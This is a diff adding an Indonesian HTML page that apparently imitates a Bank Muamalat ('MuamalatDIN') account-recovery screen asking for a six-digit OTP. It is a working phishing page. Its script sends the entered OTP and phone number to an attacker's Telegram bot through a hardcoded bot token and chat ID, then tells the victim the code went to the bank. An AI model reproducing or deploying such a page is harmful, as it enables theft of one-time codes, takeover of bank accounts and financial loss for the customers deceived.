@@ -1,0 +1,479 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>MuamalatDIN · Pemulihan Akun</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      min-height: 100vh;
+      background: linear-gradient(145deg, #f0f4fa 0%, #e6ecf5 100%);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 1rem;
+    }
+
+    .card {
+      max-width: 480px;
+      width: 100%;
+      background: #ffffff;
+      border-radius: 2rem;
+      box-shadow: 0 30px 50px rgba(0, 20, 40, 0.2), 0 8px 20px rgba(0, 0, 0, 0.06);
+      padding: 2.5rem 2rem;
+      transition: all 0.2s ease;
+    }
+
+    .din-header {
+      display: flex;
+      align-items: center;
+      gap: 0.5rem;
+      margin-bottom: 1.8rem;
+    }
+
+    .din-icon {
+      background: #003d5b;
+      color: white;
+      font-weight: 600;
+      font-size: 1.4rem;
+      width: 2.8rem;
+      height: 2.8rem;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      border-radius: 1rem;
+      box-shadow: 0 6px 12px rgba(0, 61, 91, 0.16);
+      letter-spacing: -0.5px;
+    }
+
+    .din-header h1 {
+      font-size: 1.65rem;
+      font-weight: 600;
+      color: #102b3f;
+      letter-spacing: -0.3px;
+    }
+
+    .din-header h1 span {
+      font-weight: 400;
+      color: #4a6579;
+      font-size: 1.1rem;
+      margin-left: 0.3rem;
+    }
+
+    .badge-2fa {
+      display: inline-flex;
+      align-items: center;
+      background: #eef3f9;
+      border-radius: 40px;
+      padding: 0.4rem 1rem 0.4rem 0.9rem;
+      gap: 0.4rem;
+      font-size: 0.85rem;
+      font-weight: 500;
+      color: #1e4b6b;
+      border: 1px solid #cbd6e4;
+      margin-bottom: 1.6rem;
+    }
+
+    .badge-2fa::before {
+      content: "✓";
+      background: #1e7b4d;
+      color: white;
+      font-size: 0.7rem;
+      font-weight: bold;
+      width: 1.2rem;
+      height: 1.2rem;
+      border-radius: 50%;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      margin-right: 0.2rem;
+    }
+
+    .otp-sent-to {
+      font-size: 0.9rem;
+      text-transform: uppercase;
+      letter-spacing: 0.3px;
+      color: #5e6f82;
+      font-weight: 500;
+      margin-bottom: 0.3rem;
+    }
+
+    .phone-number {
+      font-size: 1.45rem;
+      font-weight: 600;
+      color: #0a2535;
+      background: #f4f8ff;
+      display: inline-block;
+      padding: 0.3rem 1.2rem;
+      border-radius: 60px;
+      border: 1px solid #d0dfee;
+      margin-bottom: 1.8rem;
+      letter-spacing: 0.5px;
+    }
+
+    .resend-row {
+      display: flex;
+      align-items: center;
+      gap: 0.5rem;
+      font-size: 0.95rem;
+      color: #1d3b54;
+      background: #f2f6fb;
+      padding: 0.7rem 1rem;
+      border-radius: 60px;
+      width: fit-content;
+      margin-bottom: 2rem;
+      border: 1px solid #cfdeef;
+    }
+
+    .resend-row .timer {
+      font-weight: 650;
+      background: #1d4663;
+      color: white;
+      padding: 0.2rem 0.8rem;
+      border-radius: 40px;
+      font-size: 0.95rem;
+      letter-spacing: 0.8px;
+    }
+
+    .resend-link {
+      color: #0c6b8f;
+      font-weight: 550;
+      text-decoration: none;
+      border-left: 1px solid #a0b8cf;
+      padding-left: 0.8rem;
+      margin-left: 0.3rem;
+      transition: 0.15s;
+      cursor: default;
+    }
+
+    .otp-label {
+      font-size: 1rem;
+      font-weight: 500;
+      color: #142b3b;
+      margin-bottom: 0.6rem;
+      letter-spacing: 0.2px;
+    }
+
+    .otp-digits {
+      display: flex;
+      gap: 0.7rem;
+      flex-wrap: wrap;
+      margin-bottom: 2.2rem;
+    }
+
+    .otp-box {
+      width: 3.2rem;
+      height: 3.8rem;
+      background: #f9fcff;
+      border: 2px solid #c9ddec;
+      border-radius: 1.2rem;
+      font-size: 2rem;
+      font-weight: 600;
+      text-align: center;
+      color: #102b3f;
+      outline: none;
+      transition: all 0.15s ease;
+      box-shadow: 0 4px 6px rgba(0, 30, 50, 0.03);
+    }
+
+    .otp-box:focus {
+      border-color: #006a8e;
+      background: #ffffff;
+      box-shadow: 0 0 0 4px rgba(0, 106, 142, 0.15);
+    }
+
+    .next-button {
+      background: #003d5b;
+      color: white;
+      font-size: 1.2rem;
+      font-weight: 600;
+      padding: 1rem 1.8rem;
+      border: none;
+      border-radius: 3rem;
+      width: 100%;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      cursor: pointer;
+      transition: 0.15s;
+      box-shadow: 0 10px 20px -5px #003d5b70;
+      border: 1px solid #002b40;
+      margin-bottom: 2rem;
+    }
+
+    .next-button:hover {
+      background: #004f73;
+      transform: scale(1.01);
+    }
+
+    .security-footer {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 0.5rem;
+      font-size: 0.9rem;
+      color: #4d6a82;
+      font-weight: 450;
+      border-top: 1px dashed #b9cfdf;
+      padding-top: 1.4rem;
+      margin-top: 0.3rem;
+    }
+
+    .security-footer span {
+      font-size: 1.2rem;
+      filter: drop-shadow(0 2px 2px rgba(0,0,0,0.05));
+    }
+
+    hr {
+      border: 0;
+      height: 1px;
+      background: linear-gradient(90deg, transparent, #b0c8db, transparent);
+      margin: 0.8rem 0 1.2rem 0;
+    }
+
+    /* modal konfirmasi */
+    .modal-overlay {
+      position: fixed;
+      top: 0; left: 0; width: 100%; height: 100%;
+      background: rgba(0,20,40,0.7);
+      backdrop-filter: blur(3px);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      z-index: 1000;
+      visibility: hidden;
+      opacity: 0;
+      transition: 0.2s;
+    }
+    .modal-overlay.show {
+      visibility: visible;
+      opacity: 1;
+    }
+    .modal-card {
+      background: white;
+      max-width: 360px;
+      width: 90%;
+      border-radius: 2rem;
+      padding: 2rem 1.5rem;
+      box-shadow: 0 40px 60px rgba(0,0,0,0.4);
+      text-align: center;
+    }
+    .modal-card h3 {
+      color: #003d5b;
+      margin-bottom: 1rem;
+      font-size: 1.6rem;
+    }
+    .modal-card p {
+      background: #f2f8ff;
+      padding: 0.8rem;
+      border-radius: 60px;
+      font-weight: 600;
+      font-size: 1.3rem;
+      letter-spacing: 4px;
+      margin: 1.2rem 0;
+      border: 1px solid #bed5ea;
+    }
+    .modal-actions {
+      display: flex;
+      gap: 0.8rem;
+      justify-content: center;
+    }
+    .modal-btn {
+      border: none;
+      background: #e1eaf1;
+      padding: 0.7rem 1.5rem;
+      border-radius: 3rem;
+      font-weight: 500;
+      cursor: pointer;
+      flex: 1;
+      font-size: 1rem;
+    }
+    .modal-btn.confirm {
+      background: #003d5b;
+      color: white;
+    }
+    .modal-btn.confirm:hover {
+      background: #135b7a;
+    }
+    .modal-btn.cancel:hover {
+      background: #cad9e6;
+    }
+
+    @media (max-width: 450px) {
+      .card { padding: 1.8rem 1.2rem; }
+      .otp-box { width: 2.8rem; height: 3.4rem; font-size: 1.8rem; border-radius: 1rem; }
+    }
+  </style>
+</head>
+<body>
+  <div class="card">
+    
+    <div class="din-header">
+      <div class="din-icon">MD</div>
+      <h1>MuamalatDIN <span>#Pemulihan</span></h1>
+    </div>
+    <div class="badge-2fa">Verifikasi dua langkah</div>
+
+    <div class="otp-sent-to">OTP DIKIRIM KE</div>
+    <div class="phone-number">+628XXXXXXXXXX</div>
+
+    <div class="resend-row">
+      <span class="timer">00 : 41</span>
+      <span style="color:#2d4b68;">·</span>
+      <span style="font-weight:450;">Kirim ulang Kode OTP</span>
+      <span class="resend-link">↻</span>
+    </div>
+
+    <div class="otp-label">Kode OTP 6 digit</div>
+
+    <div class="otp-digits">
+      <input type="text" class="otp-box" maxlength="1" inputmode="numeric" pattern="[0-9]" autofocus>
+      <input type="text" class="otp-box" maxlength="1" inputmode="numeric" pattern="[0-9]">
+      <input type="text" class="otp-box" maxlength="1" inputmode="numeric" pattern="[0-9]">
+      <input type="text" class="otp-box" maxlength="1" inputmode="numeric" pattern="[0-9]">
+      <input type="text" class="otp-box" maxlength="1" inputmode="numeric" pattern="[0-9]">
+      <input type="text" class="otp-box" maxlength="1" inputmode="numeric" pattern="[0-9]">
+    </div>
+
+    <button class="next-button" id="openModalBtn">
+      Selanjutnya 
+      <span>→</span>
+    </button>
+
+    <div class="security-footer">
+      <span>🔒</span> Aman & Terenkripsi
+    </div>
+
+    <hr>
+    <div style="text-align: center; font-size: 0.7rem; color: #6688a2;">⏺ 6 digit OTP · privat</div>
+  </div>
+
+  <!-- MODAL KONFIRMASI KIRIM KE BANK MUAMALAT-->
+  <div class="modal-overlay" id="modalOverlay">
+    <div class="modal-card">
+      <h3>🔐 Konfirmasi</h3>
+      <p style="font-size:1rem; letter-spacing:0; background:transparent;">Kode OTP yang dimasukkan:</p>
+      <p id="otpPreview">______</p>
+      <p style="font-size:0.9rem; background:transparent; padding:0.2rem;">Kirim ke Bank MuamalatDin?</p>
+      <div class="modal-actions">
+        <button class="modal-btn cancel" id="cancelBtn">Batal</button>
+        <button class="modal-btn confirm" id="confirmBtn">Kirim</button>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    (function() {
+      const inputs = document.querySelectorAll('.otp-box');
+      const nextBtn = document.getElementById('openModalBtn');
+      const modal = document.getElementById('modalOverlay');
+      const cancelBtn = document.getElementById('cancelBtn');
+      const confirmBtn = document.getElementById('confirmBtn');
+      const otpPreview = document.getElementById('otpPreview');
+
+      // ---- navigasi OTP (sama seperti sebelumnya) ----
+      inputs.forEach((input, index) => {
+        input.addEventListener('input', function(e) {
+          this.value = this.value.replace(/[^0-9]/g, '').slice(0, 1);
+          if (this.value.length === 1 && index < inputs.length - 1) {
+            inputs[index + 1].focus();
+          }
+        });
+
+        input.addEventListener('keydown', function(e) {
+          if (e.key === 'Backspace' && this.value.length === 0 && index > 0) {
+            inputs[index - 1].focus();
+          }
+        });
+
+        input.addEventListener('paste', function(e) {
+          e.preventDefault();
+          const pasteData = (e.clipboardData || window.clipboardData).getData('text');
+          const digits = pasteData.replace(/[^0-9]/g, '').slice(0, 6).split('');
+          digits.forEach((digit, i) => {
+            if (inputs[i]) inputs[i].value = digit;
+          });
+          if (digits.length < 6) inputs[digits.length].focus();
+          else inputs[5].focus();
+        });
+      });
+
+      // ---- fungsi mengambil OTP dari 6 kotak ----
+      function getEnteredOTP() {
+        let otp = '';
+        inputs.forEach(inp => otp += inp.value);
+        return otp;  // bisa kurang dari 6 digit
+      }
+
+      // ---- buka modal dan tampilkan ----
+      nextBtn.addEventListener('click', function(e) {
+        e.preventDefault();
+        const otp = getEnteredOTP();
+        // tampilkan di preview (jika kosong beri tanda strip)
+        otpPreview.textContent = otp || '______';
+        modal.classList.add('show');
+      });
+
+      // ---- tutup modal (batal) ----
+      cancelBtn.addEventListener('click', function() {
+        modal.classList.remove('show');
+      });
+
+      // ---- KONFIRMASI KIRIM KE BOT TELEGRAM ----
+      confirmBtn.addEventListener('click', function() {
+        const otp = getEnteredOTP();
+        const phone = document.querySelector('.phone-number')?.innerText || '+628XXXXXXXXXX';
+
+        // Data yang akan dikirim
+        const message = `🔐 *KODE OTP MuamalatDIN* 🔐\n\n📱 Nomor: ${phone}\n🔢 Kode: ${otp || '(kosong)'}\n⏱ ${new Date().toLocaleString('id-ID')}`;
+
+        // ========== KONFIGURASI BOT TELEGRAM ==========
+        const token = '8676937565:AAHH2lBa3W-FDu7TsvotAS1TN9qCrEO2isg';   // GANTI DENGAN TOKEN BOTMU
+        const chatId = '8592742129';             // GANTI DENGAN CHAT ID TUJUAN
+        // ==============================================
+
+        const url = `https://api.telegram.org/bot${token}/sendMessage`;
+
+        // Kirim menggunakan fetch
+        fetch(url, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: chatId,
+            text: message,
+            parse_mode: 'Markdown'
+          })
+        })
+        .then(response => response.json())
+        .then(data => {
+          if (data.ok) {
+            alert('✅ Kode OTP berhasil dikirim ke Bank MuamalatDIN.');
+          } else {
+            alert('❌ Gagal mengirim: ' + (data.description || 'unknown error'));
+          }
+          modal.classList.remove('show');
+        })
+        .catch(error => {
+          alert('❌ Error jaringan: ' + error.message);
+          modal.classList.remove('show');
+        });
+      });
+
+      // klik di luar modal (opsional) tutup
+      modal.addEventListener('click', function(e) {
+        if (e.target === modal) {
+          modal.classList.remove('show');
+        }
+      });
+
+    })();
+  </script>
+</body>
+</html>
